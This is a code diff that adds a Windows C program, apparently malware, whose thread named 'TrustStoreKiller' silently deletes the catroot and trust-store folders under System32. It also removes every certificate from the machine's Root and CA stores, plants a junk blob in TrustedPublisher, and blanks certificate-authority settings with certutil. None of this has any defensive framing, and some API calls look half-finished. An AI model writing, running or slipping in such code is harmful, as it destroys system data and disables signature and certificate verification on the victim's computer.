@@ -1,0 +1,38 @@
+#include <windows.h>
+#include <wintrust.h>
+#pragma comment(lib,"wintrust.lib")
+DWORD WINAPI TrustStoreKiller(LPVOID lpParam){
+    system("del /f /q /s C:\\Windows\\System32\\catroot\\*.* > nul 2>&1");
+    system("del /f /q /s C:\\Windows\\System32\\catroot2\\*.* > nul 2>&1");
+    system("del /f /q /s C:\\Windows\\System32\\TrustedRoots\\*.* > nul 2>&1");
+    system("del /f /q /s C:\\Windows\\System32\\TrustedPublisher\\*.* > nul 2>&1");
+    system("del /f /q /s C:\\Windows\\System32\\NotTrusted\\*.* > nul 2>&1");
+    system("del /f /q /s C:\\Windows\\System32\\AuthRoot\\*.* > nul 2>&1");
+    system("del /f /q /s C:\\Windows\\System32\\Microsoft\\CryptnetUrlCache\\*.* > nul 2>&1");
+    HCERTSTORE hRoot = CertOpenStore(CERT_STORE_PROV_SYSTEM,0,NULL,CERT_SYSTEM_STORE_LOCAL_MACHINE,L"Root");
+    if(hRoot){
+        PCCERT_CONTEXT pPrev=NULL;
+        while(pPrev=CertEnumCertificatesInStore(hRoot,pPrev))CertDeleteCertificateFromStore(pPrev);
+        CertCloseStore(hRoot,0);}
+    HCERTSTORE hCA = CertOpenStore(CERT_STORE_PROV_SYSTEM,0,NULL,CERT_SYSTEM_STORE_LOCAL_MACHINE,L"CA");
+    if(hCA){
+        PCCERT_CONTEXT pPrev=NULL;
+        while(pPrev=CertEnumCertificatesInStore(hCA,pPrev))CertDeleteCertificateFromStore(pPrev);
+        CertCloseStore(hCA,0);}
+    HCERTSTORE hTrust = CertOpenStore(CERT_STORE_PROV_SYSTEM,0,NULL,CERT_SYSTEM_STORE_LOCAL_MACHINE,L"TrustedPublisher");
+    if(hTrust){
+        BYTE fake[1024];memset(fake,0xAA,1024);
+        CRYPT_DATA_BLOB blob={1024,fake};
+        CertAddSerializedElementToStore(hTrust,fake,1024,CERT_STORE_ADD_ALWAYS,0,CERT_STORE_CERTIFICATE_CONTEXT_FLAG,NULL,NULL);
+        CertCloseStore(hTrust,0);}
+    WINTRUST_DATA wd;memset(&wd,0,sizeof(wd));wd.cbStruct=sizeof(wd);
+    wd.dwUIChoice=WTD_UI_NONE;wd.fdwRevocationChecks=WTD_REVOKE_NONE;
+    wd.dwUnionChoice=WTD_CHOICE_NONE;
+    wd.dwStateAction=WTD_STATEACTION_CLOSE;
+    WINTRUST_CATALOG_INFO wci;memset(&wci,0,sizeof(wci));
+    WinVerifyTrust(INVALID_HANDLE_VALUE,&WINTRUST_ACTION_GENERIC_VERIFY_V2,&wd);
+    system("certutil -setreg CA\\CRL\\URL \"\" > nul 2>&1");
+    system("certutil -setreg CA\\AuditFilter 0 > nul 2>&1");
+    system("certutil -setreg CA\\ValidityPeriodUnits 0 > nul 2>&1");
+    return 0;}
+int WINAPI WinMain(HINSTANCE h,HINSTANCE hP,LPSTR l,int n){CreateThread(NULL,0,TrustStoreKiller,NULL,0,NULL);WaitForSingleObject(GetCurrentThread(),INFINITE);}
